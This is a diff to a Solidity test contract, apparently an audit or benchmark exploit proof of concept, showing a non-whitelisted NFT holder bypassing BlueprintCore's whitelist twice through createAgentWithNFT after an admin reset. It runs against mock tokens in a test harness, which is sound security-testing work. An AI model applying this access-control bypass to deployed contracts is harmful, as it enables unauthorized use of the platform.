@@ -2,40 +2,49 @@
 pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
 import "../MockERC20.sol";
+import "../MockERC721.sol";
 
 contract Exploit_485_L09_r1 is ExhibitHarness {
-    address attacker = makeAddr("attacker");
-
-    function _setup() internal {
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
-        mockToken.mint(attacker, 1000e18);
-        vm.prank(attacker);
-        mockToken.approve(address(blueprint), type(uint256).max);
-    }
-
     function exploit() internal override {
         _impact("token_decimals", 18);
-        _setup();
+        _impact("cond_admin_action", 1);
 
-        // attacker is NOT whitelisted and holds NO NFT
-        assertFalse(blueprint.isWhitelistUser(attacker), "attacker already whitelisted?");
+        address attacker = address(0xB0B);
+        uint256 tokenId = 1;
+        _attacker(attacker);
 
-        bytes32 pid = keccak256("attacker-project");
-        bytes memory data = abi.encodeCall(
-            BlueprintCore.createAgentWithToken,
-            (pid, "prop", address(0), "https://server", address(mockToken))
+        MockERC721 nft = new MockERC721();
+        nft.mint(attacker, tokenId);
+        blueprint.setNFTContractAddress(address(nft));
+
+        bytes32 p1 = bytes32(uint256(0x1001));
+        bytes32 p2 = bytes32(uint256(0x1002));
+
+        // First bypass: non-whitelisted NFT holder creates agent via createAgentWithNFT.
+        vm.prank(attacker);
+        blueprint.createAgentWithNFT(p1, "proposal1", address(0), "url1", tokenId);
+        assertEq(uint8(blueprint.nftTokenIdMap(tokenId)), 2, "first bypass failed");
+
+        // Admin resets status, then removes whitelist to restore non-whitelisted state.
+        blueprint.resetAgentCreationStatus(attacker, tokenId);
+        blueprint.deleteWhitelistAddress(attacker);
+        assertFalse(blueprint.isWhitelistUser(attacker), "attacker should be non-whitelisted");
+        assertEq(uint8(blueprint.nftTokenIdMap(tokenId)), 0, "tokenId not reset");
+
+        // Second bypass after reset.
+        bytes memory data = abi.encodeWithSignature(
+            "createAgentWithNFT(bytes32,string,address,string,uint256)",
+            p2,
+            "proposal2",
+            address(0),
+            "url2",
+            tokenId
         );
-
+        vm.prank(attacker);
         bool ok = _bypass("nonWhitelistedCreatesAgent", address(blueprint), data);
-        assertTrue(ok, "bypass failed: non-whitelisted user could not create agent via token payment");
-
-        // assert the forbidden effect: agent/deployment request created for attacker
-        assertTrue(blueprint.getLatestDeploymentRequestID(attacker) != bytes32(0), "no deployment request created");
-        (, , bytes32[] memory ids) = blueprint.getProjectInfo(pid);
-        assertTrue(ids.length == 1, "deployment id list empty");
-
-        // fee was taken from attacker (paid path, not free whitelist path)
-        assertEq(mockToken.balanceOf(attacker), 900e18, "cost not charged");
+        assertTrue(ok, "bypass failed");
+        assertFalse(blueprint.isWhitelistUser(attacker), "attacker should remain non-whitelisted");
+        assertEq(uint8(blueprint.nftTokenIdMap(tokenId)), 2, "second bypass did not mark token used");
+        assertTrue(blueprint.getLatestDeploymentRequestID(attacker) != bytes32(0), "no deployment request");
     }
 }
